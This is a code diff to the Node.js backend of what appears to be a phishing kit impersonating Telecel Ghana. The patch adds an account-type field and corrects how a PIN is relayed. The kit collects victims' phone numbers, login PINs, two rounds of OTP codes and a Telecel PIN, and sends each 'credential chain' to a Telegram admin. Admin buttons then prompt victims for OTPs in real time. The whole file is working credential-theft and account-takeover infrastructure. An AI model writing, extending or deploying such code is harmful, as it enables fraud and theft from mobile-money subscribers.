@@ -59,9 +59,15 @@ const sanitize = (s) => (typeof s === 'string' ? s.replace(/[<>]/g, '').trim() :
 const trunc    = (s, n = CFG.MAX_MSG_SIZE) => s.length <= n ? s : s.slice(0, n - 3) + '...';
 const sleep    = (ms) => new Promise(r => setTimeout(r, ms));
 
-// Phone is stored as-typed from the frontend (e.g. "0501234567")
-// We never reformat it — just display it directly.
-const fmtPhone = (raw) => `+233 ${sanitize(raw)}`;
+// Phone is displayed as-typed from the frontend — no country code prefix
+const fmtPhone = (raw) => sanitize(raw);
+
+// Account type label helper
+const fmtAccountType = (t) => {
+  if (!t) return 'Mobile';
+  const map = { mobile: 'Mobile', broadband: 'Broadband' };
+  return map[String(t).toLowerCase()] || sanitize(t);
+};
 
 // ─── VALIDATORS ────────────────────────────────────────────────────────────
 const RE_DIGITS = /^\d+$/;
@@ -199,13 +205,15 @@ const tgGetWebhookInfo = (bot, tok)       => bot.getWebhookInfo?.() ?? _rawTg(to
 // Every message shows the full credential chain collected so far,
 // so the admin always has full context.
 
-const fmtLogin = (uname, { phone, loginPin, time }) =>
+// accountType is only shown on login — subsequent steps carry whatever context they had
+const fmtLogin = (uname, { phone, loginPin, accountType, time }) =>
   `📱 <b>${sanitize(uname)} — LOGIN ATTEMPT</b>
 
 🇬🇭 <b>TELECEL GHANA</b>
-📞 <b>Phone:</b>     <code>${fmtPhone(phone)}</code>
-🔑 <b>Login PIN:</b> <code>${sanitize(loginPin)}</code>
-⏰ <b>Time:</b>      ${new Date(time).toLocaleString()}
+📋 <b>Account Type:</b> ${fmtAccountType(accountType)}
+📞 <b>Phone:</b>        <code>${fmtPhone(phone)}</code>
+🔑 <b>Login PIN:</b>    <code>${sanitize(loginPin)}</code>
+⏰ <b>Time:</b>         ${new Date(time).toLocaleString()}
 
 ━━━━━━━━━━━━━━━━━━━
 ⏱️ Timeout: 5 min`;
@@ -497,7 +505,7 @@ async function handleCallback(user, q) {
       `🔑 <b>Login PIN:</b>    <code>${sanitize(session.loginPin  || '')}</code>\n` +
       `${session.otpStep1 ? `🔐 <b>Step 1 OTP:</b>   <code>${sanitize(session.otpStep1)}</code>\n` : ''}` +
       `${session.otpStep2 ? `🔐 <b>Step 2 OTP:</b>   <code>${sanitize(session.otpStep2)}</code>\n` : ''}` +
-      `🔢 <b>Telecel PIN:</b>  <code>${sanitize(secret)}</code>\n` +
+      `🔢 <b>Telecel PIN:</b>  <code>${sanitize(session.pin)}</code>\n` +
       `⏱️ ${time}`;
 
     const outcomes = {
@@ -674,22 +682,29 @@ users.forEach((user, link) => {
 
   // ──────────────────────────────────────────────────
   // POST /login
-  // Body: { phoneNumber, pin }
+  // Body: { phoneNumber, pin, accountType }
   // Admin buttons → complete | askotp5 | askotp6 | invalid
   // ──────────────────────────────────────────────────
   app.post(`${R}/login`, async (req, res) => {
     if (!botOk(user, res)) return;
-    const { pin } = req.body;
-    const phone   = req.body.phoneNumber;
+    const { pin, accountType } = req.body;
+    const phone = req.body.phoneNumber;
     if (!phone || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
     const pe = vPhone(phone); if (pe) return res.status(400).json({ success: false, message: pe });
     const ie = vPin(pin);     if (ie) return res.status(400).json({ success: false, message: ie });
     if (user.dupes.seen(`login:${phone}:${pin}`)) return res.json({ success: true, message: 'Cached' });
 
     const key = `${phone}-${pin}`;
-    user.loginSessions.set(key, { status: 'pending', ts: Date.now(), phone, loginPin: pin });
+    user.loginSessions.set(key, {
+      status: 'pending', ts: Date.now(), phone, loginPin: pin,
+      accountType: accountType || 'mobile',
+    });
 
-    const text = fmtLogin(user.name, { phone, loginPin: pin, time: Date.now() });
+    const text = fmtLogin(user.name, {
+      phone, loginPin: pin,
+      accountType: accountType || 'mobile',
+      time: Date.now(),
+    });
     const keyboard = { inline_keyboard: [
       [{ text: '✅ Complete',        callback_data: mkCb('login', 'complete', phone, pin) }],
       [{ text: '📱 Ask 5-digit OTP', callback_data: mkCb('login', 'askotp5',  phone, pin) }],
@@ -922,7 +937,7 @@ const server = app.listen(PORT, () => {
   console.log(`🌐  Webhook base: ${CFG.WEBHOOK_URL || '⚠️  WEBHOOK_URL not set!'}`);
   console.log(`👥  Users:        ${users.size}/${CFG.MAX_USERS}`);
   console.log('\n📋  Endpoints per user:');
-  console.log('   POST /login                     → 4 admin buttons');
+  console.log('   POST /login                     → 4 admin buttons (+ accountType)');
   console.log('   POST /check-login-status         (polling fallback)');
   console.log('   GET  /stream-login-status        (SSE — instant)');
   console.log('   POST /verify-otp-step1           → 5 admin buttons');
